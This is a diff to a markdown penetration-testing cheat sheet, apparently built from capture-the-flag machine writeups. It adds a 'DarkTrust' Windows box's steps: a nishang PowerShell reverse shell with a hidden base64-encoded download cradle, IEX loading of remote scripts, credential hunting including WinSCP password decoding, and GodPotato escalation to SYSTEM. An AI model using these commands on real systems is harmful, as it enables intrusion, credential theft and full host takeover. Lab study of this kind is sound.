@@ -192,6 +192,8 @@ searchsploit -m php/webapps/52031.php
 | `searchsploit` | [Connected](/writeups/machines/connected/) (FreePBX) |
 | `dpkg -l` on the box | [Cohort](/writeups/machines/cohort/) (a held-back PackageKit) |
 | `--version` of an odd SUID binary | [Spindle](/writeups/machines/spindle/) (old `ntfs-3g` with a GitHub advisory; a dead end there) |
+| No version at all: the box's IIS logo + "what IIS bug just came out?" | [DarkTrust](/writeups/machines/darktrust/) (site timed out; NemesIIS → CVE-2026-142748) |
+| A PoC index searched for recent Windows local privesc bugs | [DarkTrust](/writeups/machines/darktrust/) (Servicing Stack, "Trustfall" → CVE-2026-88235) |
 
 ## Foothold
 
@@ -217,6 +219,25 @@ export TERM=xterm
 
 *Seen in:* [Silentium](/writeups/machines/silentium/), and my FireFlow notes (not published yet).
 
+**Windows reverse shell (PowerShell)**
+
+```bash
+cp /usr/share/nishang/Shells/Invoke-PowerShellTcp.ps1 rev.ps1
+echo "Invoke-PowerShellTcp -Reverse -IPAddress $LHOST -Port 443" >> rev.ps1
+python3 -m http.server 80
+rlwrap nc -lvnp 443
+CMD="IEX(New-Object Net.WebClient).DownloadString('http://$LHOST/rev.ps1')"
+B64=$(echo -n "$CMD" | iconv -t UTF-16LE | base64 -w0)
+# then have the target run:  powershell -nop -w hidden -enc $B64
+```
+
+- A `bash -i >& /dev/tcp/…` one-liner does nothing on Windows: there is no bash. Use nishang's `Invoke-PowerShellTcp` (`sudo apt install nishang`).
+- `echo … >> rev.ps1` adds the call at the bottom, so the script connects back as soon as it's loaded.
+- `iconv -t UTF-16LE | base64 -w0`: `-enc` wants base64 of *UTF-16LE* text, one line. Encoding it means no quotes break when the command goes through an exploit's `--cmd`.
+- `-nop` no profile · `-w hidden` no window.
+
+*Seen in:* [DarkTrust](/writeups/machines/darktrust/) (sent through the NemesIIS PoC).
+
 **A more stable way in: plant an SSH key**
 
 ```bash
@@ -237,13 +258,15 @@ python3 -m http.server 8000                                 # on Kali, in the fo
 wget http://$LHOST:8000/linpeas.sh -O /tmp/linpeas.sh        # Linux target
 curl http://$LHOST:8000/linpeas.sh -o /tmp/linpeas.sh        # Linux target, no wget
 iwr http://$LHOST:8000/winPEASx64.exe -OutFile C:\Windows\Temp\wp.exe   # Windows PowerShell
+curl.exe -o C:\Users\Public\tool.exe http://$LHOST:8000/tool.exe       # Windows, any shell
 impacket-smbserver share . -smb2support                      # on Kali, then on Windows: copy \\LHOST\share\file .
 scp ./file user@$IP:/tmp/                                    # when you have SSH
 ```
 
 - `-O` / `-o` output file · `iwr` = `Invoke-WebRequest` · `-smb2support` makes the share work with modern Windows.
+- Type `curl.exe`, not `curl`: in Windows PowerShell `curl` is an alias for `iwr` and takes different flags. `C:\Users\Public` is writable by everyone.
 
-*Seen in:* [Connected](/writeups/machines/connected/) (linpeas over HTTP), [TwoMillion](/writeups/machines/twomillion/) (`scp` of a PoC), [Unclaimed](/writeups/machines/unclaimed/) (`iwr`).
+*Seen in:* [Connected](/writeups/machines/connected/) (linpeas over HTTP), [TwoMillion](/writeups/machines/twomillion/) (`scp` of a PoC), [Unclaimed](/writeups/machines/unclaimed/) (`iwr`), [DarkTrust](/writeups/machines/darktrust/) (`iwr` for the PoC and DLL, `curl.exe` for GodPotato).
 
 ## Lateral movement
 
@@ -314,7 +337,9 @@ dir C:\Users
 - The groups tell you which door a user can walk through: **Remote Management Users** → WinRM, **Remote Desktop Users** → RDP, **Administrators** → `psexec` / `wmiexec`.
 - `dir C:\Users` everyone who has ever logged in here has a profile folder.
 
-*Seen in:* [Unclaimed](/writeups/machines/unclaimed/) (`net user` + `net localgroup administrators` pointed at `svc_wtbackup` as the next account).
+- First check you aren't *already* the user who owns the interesting stuff (`whoami`, then list your own profile): on DarkTrust the web shell was already `svc_web`.
+
+*Seen in:* [Unclaimed](/writeups/machines/unclaimed/) (`net user` + `net localgroup administrators` pointed at `svc_wtbackup` as the next account), [DarkTrust](/writeups/machines/darktrust/) (`net user sarah` showed **Remote Desktop Users**, and 3389 was open).
 
 **Find saved credentials**
 
@@ -322,16 +347,19 @@ dir C:\Users
 cmdkey /list
 type (Get-PSReadLineOption).HistorySavePath
 Get-ChildItem C:\inetpub, C:\Users, C:\ProgramData -Recurse -Include *.config,*.ini,*.xml,*.txt,*.kdbx -ErrorAction SilentlyContinue | Select-String -Pattern "pass" -List
+Get-ChildItem C:\ -Recurse -Include *.txt,*.ps1,*.bat,*.xml,*.config,*.ini,*.rdp,*.kdbx -ErrorAction SilentlyContinue | Select-String -Pattern "sarah" -List | Select Path
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
 ```
 
 - `cmdkey /list` credentials Windows saved for other hosts or users.
-- `(Get-PSReadLineOption).HistorySavePath` the PowerShell history file, Windows' `.bash_history`.
+- `(Get-PSReadLineOption).HistorySavePath` the PowerShell history file, Windows' `.bash_history`. **(standard)**
 - `Select-String -List` first hit per file (Windows `grep -l`) · `-Include` which extensions to read · `web.config` under `C:\inetpub` often holds a database connection string.
-- `Winlogon` may hold an auto-logon `DefaultUserName` / `DefaultPassword`. **(standard)** for the four above.
+- Search for the *next user's name*, not only "pass": a file that mentions them is often their saved login. `| Select Path` prints just the file names.
+- `Winlogon` may hold an auto-logon `DefaultUserName` / `DefaultPassword`. **(standard)**
 - A database on the box can store credentials for *other* accounts: on Unclaimed, MSSQL's credential store held `svc_wtbackup`'s password, read with PowerUpSQL's `Get-MSSQLCredentialPasswords` (watch for `len()` truncating it; `datalength()` is right).
+- Client apps save sessions too. `C:\Program Files\WinSCP\WinSCP.ini` (or `HKCU\Software\Martin Prikryl\WinSCP 2\Sessions`) has `HostName`, `UserName` and a hex `Password`. That password is only obfuscated: decode it offline with the host and user, as in [DarkTrust](/writeups/machines/darktrust/) (decode script in the writeup).
 
-*Seen in:* [Unclaimed](/writeups/machines/unclaimed/) (MSSQL stored credential).
+*Seen in:* [Unclaimed](/writeups/machines/unclaimed/) (MSSQL stored credential), [DarkTrust](/writeups/machines/darktrust/) (`cmdkey` and `web.config` empty, the username search found `WinSCP.ini`).
 
 **MSSQL: move between logins**
 
@@ -362,7 +390,7 @@ impacket-psexec "$DOMAIN/$USER:$PASS@$IP"
 - `xfreerdp` RDP on 3389 · `/cert:ignore` skip the certificate prompt · `/dynamic-resolution` the desktop follows the window size. Sometimes only one of WinRM / RDP lets a user in, so try both.
 - `wmiexec` / `psexec` need local admin: `wmiexec` runs as that user, `psexec` installs a service and gives SYSTEM (louder).
 
-*Seen in:* [Support](/writeups/machines/support/) (`evil-winrm`, later `wmiexec` with a Kerberos ticket), [Unclaimed](/writeups/machines/unclaimed/) (`evil-winrm`), [Touch](/writeups/machines/touch/) (`evil-winrm` refused, `xfreerdp` worked), [Layover](/writeups/machines/layover/) (`xfreerdp`).
+*Seen in:* [Support](/writeups/machines/support/) (`evil-winrm`, later `wmiexec` with a Kerberos ticket), [Unclaimed](/writeups/machines/unclaimed/) (`evil-winrm`), [Touch](/writeups/machines/touch/) (`evil-winrm` refused, `xfreerdp` worked), [Layover](/writeups/machines/layover/) (`xfreerdp`), [DarkTrust](/writeups/machines/darktrust/) (`xfreerdp` as sarah; Server Core opens SConfig, option 15 gives PowerShell).
 
 **Run a command as another user (standard)**
 
@@ -388,7 +416,7 @@ tasklist /fi "PID eq 1234"
 - `netstat -ano` = `ss -tulnp` (`-o` shows the owning PID) · `tasklist /fi "PID eq …"` names the process.
 - `chisel.exe` works the same as on Linux, with the server on Kali.
 
-*Seen in:* [Unclaimed](/writeups/machines/unclaimed/) (`IEX` to load the fixed PowerUpSQL script).
+*Seen in:* [Unclaimed](/writeups/machines/unclaimed/) (`IEX` to load the fixed PowerUpSQL script), [DarkTrust](/writeups/machines/darktrust/) (`IEX` for the reverse shell and PrivescCheck).
 
 ### LM: Crack and reuse
 
@@ -491,13 +519,15 @@ net user
 net localgroup administrators
 cmdkey /list
 .\winPEASx64.exe
+IEX (New-Object Net.WebClient).DownloadString('http://<LHOST>/PrivescCheck.ps1'); Invoke-PrivescCheck
 ```
 
 - `whoami /priv` the single most useful command here (see the table) · `cmdkey /list` saved credentials.
+- `PrivescCheck` (itm4n) is a PowerShell-only winPEAS, loaded in memory with `IEX`. It didn't run on DarkTrust, so keep winPEAS and manual checks as a fallback.
 
 | Privilege | What it gives you | Seen in |
 | --- | --- | --- |
-| `SeImpersonatePrivilege` | SYSTEM with a "potato" tool (GodPotato, PrintSpoofer) | — |
+| `SeImpersonatePrivilege` | SYSTEM with a "potato" tool (GodPotato, PrintSpoofer) | [DarkTrust](/writeups/machines/darktrust/) |
 | `SeBackupPrivilege` | read any file: `robocopy /b <dir> C:\Windows\Temp <file>`, or `reg save hklm\sam` + `reg save hklm\system` | [Unclaimed](/writeups/machines/unclaimed/) |
 | `SeRestorePrivilege` | write any file | [Unclaimed](/writeups/machines/unclaimed/) |
 | `SeDebugPrivilege` | dump LSASS for credentials | — |
@@ -507,6 +537,31 @@ impacket-secretsdump -sam sam -system system LOCAL
 ```
 
 - Offline: reads hashes out of the saved SAM and SYSTEM hives (`LOCAL` = from files, not over the network).
+
+**SeImpersonate → SYSTEM (GodPotato)**
+
+```powershell
+cd C:\Users\Public
+curl.exe -o gp.exe http://<LHOST>/GodPotato-NET4.exe
+.\gp.exe -cmd "cmd /c whoami"
+```
+
+- Grab it on Kali from the GodPotato releases page · `-NET4` is the build for the .NET 4 that ships with modern Windows · `-cmd` runs one command as SYSTEM. Start with `whoami`, then whatever you need (a reverse shell, reading a file).
+- Service accounts (`NETWORK SERVICE`, `LOCAL SERVICE`, `IIS APPPOOL\…`) have `SeImpersonatePrivilege` by default, so a shell as one of them is one step from SYSTEM.
+
+*Seen in:* [DarkTrust](/writeups/machines/darktrust/).
+
+**Windows privesc CVEs (cross-compile the PoC)**
+
+```bash
+x86_64-w64-mingw32-gcc poc.c -o poc.exe -municode -lole32 -loleaut32 -luuid
+```
+
+- `x86_64-w64-mingw32-gcc` builds a 64-bit Windows `.exe` from C on Kali (`sudo apt install mingw-w64`) · `-municode` for PoCs whose entry point is `wmain` · `-lole32 -loleaut32 -luuid` link the COM libraries that PoCs touching Windows services usually need.
+- Find candidates from the build number (nmap's `rdp-ntlm-info` shows it, or `systeminfo` on the box) and search a PoC index for recent local privilege-escalation bugs.
+- Check `whoami` the moment the callback lands. On DarkTrust, Trustfall ([CVE-2026-88235](/writeups/machines/darktrust/)) got a DLL loaded by a Windows component, but it ran as `NETWORK SERVICE`, not SYSTEM. That's why "add sarah to Administrators" failed. `SeImpersonate` + GodPotato (above) finished it.
+
+*Seen in:* [DarkTrust](/writeups/machines/darktrust/).
 
 ## Active Directory
 
